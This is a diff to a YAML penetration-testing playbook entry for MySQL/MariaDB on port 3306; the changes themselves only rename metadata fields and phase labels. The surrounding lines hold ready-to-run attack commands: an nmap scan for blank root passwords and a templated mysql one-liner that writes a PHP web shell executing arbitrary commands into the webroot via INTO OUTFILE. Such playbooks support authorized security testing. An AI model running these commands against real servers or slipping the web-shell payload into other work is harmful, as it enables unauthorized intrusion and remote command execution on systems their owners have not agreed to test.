@@ -1,5 +1,6 @@
 id: mysql
 title: MySQL / MariaDB Database Exploitation (Port 3306)
+kind: service
 category: network
 description: Methodology for MySQL and MariaDB database on port 3306. Covers version scanning, remote connection, dumping password hashes, and dropping web shells via INTO OUTFILE.
 triggers:
@@ -13,7 +14,7 @@ tags:
 techniques:
   - id: mysql-nmap-auth
     title: MySQL Version & Empty Root Password Check
-    phase: reconnaissance
+    phase: recon
     purpose: Scan MySQL on port 3306 to retrieve server version, verify remote connection permissions, and check for blank root passwords.
     commands:
       - cmd: nmap -p 3306 --script mysql-enum,mysql-info,mysql-empty-password -sV {{TARGET}}
@@ -39,7 +40,7 @@ techniques:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-mysql
   - id: mysql-into-outfile
     title: Web Shell Drop via INTO OUTFILE
-    phase: exploitation
+    phase: foothold
     purpose: If MySQL user has FILE privilege and webroot path is known, write a PHP web shell directly into `/var/www/html/`.
     commands:
       - cmd: mysql -u '{{USERNAME|root}}' -p'{{PASSWORD}}' -h {{TARGET}} -e "SELECT '<?php system(\$_GET[\"cmd\"]); ?>' INTO OUTFILE '/var/www/html/shell.php';"
